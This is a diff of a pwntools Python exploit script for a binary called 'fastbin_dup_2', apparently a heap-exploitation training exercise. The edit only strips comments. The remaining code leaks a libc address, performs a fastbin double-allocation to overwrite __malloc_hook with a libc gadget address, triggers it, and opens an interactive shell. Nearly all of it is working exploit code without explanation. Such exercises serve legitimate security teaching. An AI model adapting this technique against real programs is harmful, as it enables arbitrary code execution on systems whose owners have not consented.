@@ -2,8 +2,7 @@
 from pwn import *
 
 elf = context.binary = ELF("fastbin_dup_2")
-libc = ELF(elf.runpath + b"/libc.so.6") # elf.libc broke again
-
+libc = ELF(elf.runpath + b"/libc.so.6") 
 gs = '''
 continue
 '''
@@ -40,9 +39,6 @@ io.recvuntil(b"puts() @ ")
 libc.address = int(io.recvline(), 16) - libc.sym.puts
 io.timeout = 0.1
 
-# =============================================================================
-
-# =-=-=- EXAMPLE -=-=-=
 
 # Request two 0x50-sized chunks.
 chunk_A = malloc(0x48, b"A"*8)
@@ -74,6 +70,5 @@ malloc(0x58, b"Y")
 malloc(0x58, b"Y"*48 + p64(libc.sym.__malloc_hook-35))
 malloc(0x28, b"Y"*0x13 + p64(libc.address+0xe1fa1))
 malloc(1, b"")
-# =============================================================================
 
 io.interactive()
